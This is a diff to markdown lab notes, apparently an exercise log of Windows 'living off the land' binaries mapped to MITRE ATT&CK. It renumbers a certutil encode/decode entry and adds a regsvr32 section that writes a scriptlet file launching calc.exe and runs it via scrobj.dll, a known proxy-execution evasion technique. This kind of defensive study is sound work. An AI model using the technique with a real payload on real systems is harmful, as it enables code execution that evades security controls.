@@ -188,6 +188,9 @@ The output lists the installed Quick Fix Engineering (QFE) updates, the operatin
 ##### 5. Map it to the MITRE ATT&CK ID.
 ##### 6. Clean up: delete whatever it created, close whatever it spawned.
 
+
+***
+
 * Make the temp file:
 ````
 mkdir C:\temp
@@ -232,7 +235,7 @@ bitsadmin /reset
 
 
 * Make another temp file
-1. certutil.exe encode/decode
+2. certutil.exe encode/decode
 
 * Commands:
 ````
@@ -267,7 +270,32 @@ del C:\temp\secret.txt,C:\temp\secret.b64,C:\temp\decoded.txt
 ````
 
 
+***
 
+3. regsvr32.exe
+
+* Commands:
+````
+@'
+<?xml version="1.0"?>
+<scriptlet>
+<registration progid="Demo" classid="{F0001111-0000-0000-0000-0000FEEDACDC}">
+<script language="JScript">
+<![CDATA[
+    new ActiveXObject("WScript.Shell").Run("calc.exe");
+]]>
+</script>
+</registration>
+</scriptlet>
+'@ | Set-Content -Path C:\temp\demo.sct -Encoding ascii
+````
+
+````
+regsvr32.exe /s /u /i:C:\temp\demo.sct scrobj.dll
+````
+
+* Screenshot:
+<img width="876" height="831" alt="image" src="https://github.com/user-attachments/assets/0828b238-6d44-4fe0-9fc6-8aacf383bffc" />
 
 
 
